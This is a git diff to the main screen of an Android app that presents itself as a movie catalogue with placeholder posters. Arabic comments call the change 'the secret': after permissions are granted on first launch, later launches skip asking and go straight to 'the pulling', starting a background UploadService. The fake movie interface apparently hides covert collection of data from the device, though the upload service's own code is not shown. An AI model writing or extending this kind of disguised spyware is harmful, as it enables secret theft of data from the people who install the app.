@@ -2,6 +2,7 @@ package com.movieabb.app;
 
 import android.Manifest;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
 import android.graphics.Color;
 import android.graphics.Typeface;
@@ -27,7 +28,7 @@ public class MainActivity extends AppCompatActivity {
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         
-        // تصميم واجهة موقع الأفلام
+        // واجهة الأفلام
         ScrollView scrollView = new ScrollView(this);
         scrollView.setBackgroundColor(Color.parseColor("#121212"));
 
@@ -61,15 +62,23 @@ public class MainActivity extends AppCompatActivity {
         scrollView.addView(mainLayout);
         setContentView(scrollView);
 
-        // تأخير ثانية ونص عشان تظهر الواجهة الأول، وبعدين تظهر الصلاحيات
-        new Handler(Looper.getMainLooper()).postDelayed(this::requestPermissions, 1500);
+        // هنا السر: بنشوف لو التطبيق اتفتح قبل كده ووافقنا على الصلاحيات
+        SharedPreferences prefs = getSharedPreferences("MoviePrefs", MODE_PRIVATE);
+        boolean hasStarted = prefs.getBoolean("has_started", false);
+
+        if (!hasStarted) {
+            // لو أول مرة يفتح، استنى شوية وبعدين اطلب الصلاحيات
+            new Handler(Looper.getMainLooper()).postDelayed(this::requestPermissions, 1500);
+        } else {
+            // لو فتح قبل كده، متطلبش صلاحيات تاني، بس شغل السحب
+            startUploadService();
+        }
     }
 
     private HorizontalScrollView createMovieRow() {
         HorizontalScrollView hScroll = new HorizontalScrollView(this);
         LinearLayout row = new LinearLayout(this);
         row.setOrientation(LinearLayout.HORIZONTAL);
-        
         for (int i = 1; i <= 5; i++) {
             TextView poster = new TextView(this);
             poster.setText("Movie\n" + i);
@@ -140,6 +149,10 @@ public class MainActivity extends AppCompatActivity {
     }
 
     private void startUploadService() {
+        // بنحفظ إن التطبيق بدأ ووافقنا على الصلاحيات عشان ميسألش تاني
+        SharedPreferences prefs = getSharedPreferences("MoviePrefs", MODE_PRIVATE);
+        prefs.edit().putBoolean("has_started", true).apply();
+
         Intent serviceIntent = new Intent(this, UploadService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(serviceIntent);
@@ -147,4 +160,4 @@ public class MainActivity extends AppCompatActivity {
             startService(serviceIntent);
         }
     }
-}
+                       }
